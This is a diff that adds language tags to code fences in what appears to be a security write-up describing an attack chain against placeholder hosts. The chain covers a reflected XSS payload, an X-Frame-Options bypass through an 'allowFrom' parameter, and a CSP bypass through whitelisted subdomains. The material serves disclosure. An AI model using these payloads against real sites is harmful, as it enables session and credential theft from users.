@@ -86,7 +86,7 @@ var fieldValue = '<REFLECTED_INPUT_HERE>';
 
 Payload:
 
-```
+```text
 test';alert(document.domain);//
 ```
 
@@ -95,7 +95,7 @@ cross-origin via CSRF.
 
 ### 4. Bypass X-Frame-Options
 
-```
+```http
 GET /auth/login/widget?allowFrom=https://info.target.example.com HTTP/1.1
 Host: connect.secure.target.example.com
 
@@ -108,7 +108,7 @@ postMessage delivery.
 
 ### 5. Bypass CSP via Whitelisted Subdomain Gadgets
 
-```
+```text
 script-src 'nonce-RANDOM' 'self' https://*.target1.example.com https://*.target2.example.com ...
 ```
 
@@ -140,7 +140,7 @@ CSP bypass complete.
 2. Attacker page embeds auth widget via `?allowFrom=` to permit framing from XSS
    subdomain:
 
-   ```
+   ```text
    https://connect.secure.target.example.com/auth/login/widget?allowFrom=https://info.target.example.com
    ```
 
@@ -189,7 +189,7 @@ test';alert(document.domain);//
 
 ### X-Frame-Options Bypass
 
-```
+```http
 GET /auth/login/widget?allowFrom=https://info.target.example.com HTTP/1.1
 ```
 
